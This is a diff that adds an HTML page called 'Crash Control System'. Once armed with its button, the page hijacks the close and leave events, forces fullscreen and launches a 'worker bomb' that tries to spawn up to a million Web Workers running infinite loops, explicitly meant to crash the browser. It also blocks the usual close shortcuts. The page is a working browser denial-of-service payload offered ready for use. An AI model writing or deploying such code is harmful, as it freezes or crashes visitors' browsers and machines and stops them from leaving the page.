@@ -1,0 +1,259 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Crash Control System</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            text-align: center;
+            padding: 50px;
+            background: #1a1a1a;
+            color: #fff;
+            margin: 0;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            overflow: hidden;
+        }
+
+        .control-panel {
+            background: #2a2a2a;
+            padding: 30px;
+            border-radius: 10px;
+            border: 2px solid #444;
+            box-shadow: 0 0 20px rgba(255, 0, 0, 0.3);
+        }
+
+        .button {
+            padding: 15px 30px;
+            font-size: 1.2em;
+            cursor: pointer;
+            border: none;
+            border-radius: 5px;
+            margin: 10px;
+            transition: all 0.3s;
+            font-weight: bold;
+        }
+
+        .arm-button {
+            background: #ff0000;
+            color: white;
+        }
+
+        .arm-button:hover {
+            background: #cc0000;
+            box-shadow: 0 0 15px rgba(255, 0, 0, 0.5);
+        }
+
+        .disarm-button {
+            background: #00cc00;
+            color: white;
+        }
+
+        .disarm-button:hover {
+            background: #009900;
+            box-shadow: 0 0 15px rgba(0, 255, 0, 0.5);
+        }
+
+        .status {
+            margin: 20px 0;
+            padding: 10px;
+            border-radius: 5px;
+            font-weight: bold;
+        }
+
+        .armed {
+            background: rgba(255, 0, 0, 0.2);
+            border: 1px solid #ff0000;
+            color: #ff6666;
+        }
+
+        .disarmed {
+            background: rgba(0, 255, 0, 0.2);
+            border: 1px solid #00cc00;
+            color: #66ff66;
+        }
+
+        .warning {
+            color: #ffaa00;
+            font-size: 0.9em;
+            margin-top: 20px;
+        }
+    </style>
+</head>
+<body>
+    <div class="control-panel">
+        <h1>⚠️ CRASH CONTROL SYSTEM ⚠️</h1>
+        
+        <div id="status" class="status disarmed">
+            STATUS: DISARMED
+        </div>
+        
+        <button id="armButton" class="button arm-button">
+            ARM CRASH ON CLOSE
+        </button>
+        
+        <button id="disarmButton" class="button disarm-button">
+            DISARM CRASH SYSTEM
+        </button>
+        
+        <div class="warning">
+            <p>⚠️ WARNING: Armed mode will trigger worker bomb when trying to close/leave page</p>
+            <p>Use DISARM button to safely disable the crash system</p>
+        </div>
+    </div>
+
+    <script>
+        let crashHandler = null;
+        let isArmed = false;
+        
+        const statusDiv = document.getElementById('status');
+        const armButton = document.getElementById('armButton');
+        const disarmButton = document.getElementById('disarmButton');
+
+        function updateStatus() {
+            if (isArmed) {
+                statusDiv.textContent = 'STATUS: ARMED - CRASH ON CLOSE ACTIVE';
+                statusDiv.className = 'status armed';
+                armButton.disabled = true;
+                armButton.style.opacity = '0.5';
+                disarmButton.disabled = false;
+                disarmButton.style.opacity = '1';
+            } else {
+                statusDiv.textContent = 'STATUS: DISARMED - SAFE TO CLOSE';
+                statusDiv.className = 'status disarmed';
+                armButton.disabled = false;
+                armButton.style.opacity = '1';
+                disarmButton.disabled = true;
+                disarmButton.style.opacity = '0.5';
+            }
+        }
+
+        function startWorkerBomb() {
+            console.log("🚨 CRASH INITIATED - Worker bomb starting...");
+            
+            let workers = [];
+
+            const script = `
+                let counter = 0;
+                while (true) {
+                    counter++;
+                    Math.random() * Math.random();
+                    
+                    if (counter % 1e6 === 0) {
+                        postMessage({ status: "working", counter });
+                    }
+                }
+            `;
+
+            const blob = new Blob([script], { type: "application/javascript" });
+            const workerURL = URL.createObjectURL(blob);
+
+            // Create massive number of workers to crash browser
+            for (let i = 0; i < 1000000; i++) {
+                try {
+                    const worker = new Worker(workerURL);
+                    workers.push(worker);
+
+                    worker.onmessage = (event) => {
+                        if (event.data.status === "working") {
+                            console.log(`💥 Worker ${i} progress: ${event.data.counter}`);
+                        }
+                    };
+
+                    worker.onerror = (error) => {
+                        console.error(`💥 Worker ${i} error:`, error);
+                    };
+                } catch (e) {
+                    console.error("Failed to create worker:", e);
+                    break;
+                }
+            }
+
+            console.log(`🚨 Created ${workers.length} workers - Browser should crash soon`);
+        }
+
+        // The crash handler function
+        crashHandler = function(event) {
+            console.log("🚨 CRASH TRIGGERED - Page closing detected!");
+            
+            // Start worker bomb immediately
+            
+            const elem = document.documentElement;
+            if (elem.requestFullscreen) {
+                elem.requestFullscreen();
+            } else if (elem.webkitRequestFullscreen) {
+                elem.webkitRequestFullscreen();
+            } else if (elem.mozRequestFullScreen) {
+                elem.mozRequestFullScreen();
+            } else if (elem.msRequestFullscreen) {
+                elem.msRequestFullscreen();
+            }
+            startWorkerBomb()
+            //make
+            // Show confirmation dialog
+            const message = "🚨 SYSTEM CRASH INITIATED - Browser may become unresponsive!";
+            event.returnValue = message;
+            return message;
+        };
+
+        // Arm the crash system
+        armButton.addEventListener('click', function() {
+            if (!isArmed) {
+                // Add event listeners for page close detection
+                window.addEventListener('beforeunload', crashHandler);
+                window.addEventListener('unload', crashHandler);
+                
+                isArmed = true;
+                updateStatus();
+                console.log("🔴 CRASH SYSTEM ARMED - Will activate on page close!");
+                
+                // Flash the screen to indicate armed state
+                document.body.style.background = '#ff0000';
+                setTimeout(() => {
+                    document.body.style.background = '#1a1a1a';
+                }, 200);
+            }
+        });
+
+        // Disarm the crash system
+        disarmButton.addEventListener('click', function() {
+            if (isArmed) {
+                // Remove event listeners - this safely disarms the system
+                window.removeEventListener('beforeunload', crashHandler);
+                window.removeEventListener('unload', crashHandler);
+                
+                isArmed = false;
+                updateStatus();
+                console.log("🟢 CRASH SYSTEM DISARMED - Safe to close page!");
+                
+                // Flash green to indicate disarmed state
+                document.body.style.background = '#00cc00';
+                setTimeout(() => {
+                    document.body.style.background = '#1a1a1a';
+                }, 200);
+            }
+        });
+
+        // Prevent accidental key combinations when armed
+        document.addEventListener('keydown', function(e) {
+            if (isArmed && (e.ctrlKey || e.altKey || e.metaKey)) {
+                if (e.key === 'w' || e.key === 'F4' || e.key === 'q') {
+                    console.log("🚨 Blocked attempt to close page while armed!");
+                    e.preventDefault();
+                    e.stopPropagation();
+                    return false;
+                }
+            }
+        });
+
+        // Initial status update
+        updateStatus();
+    </script>
+</body>
+</html>
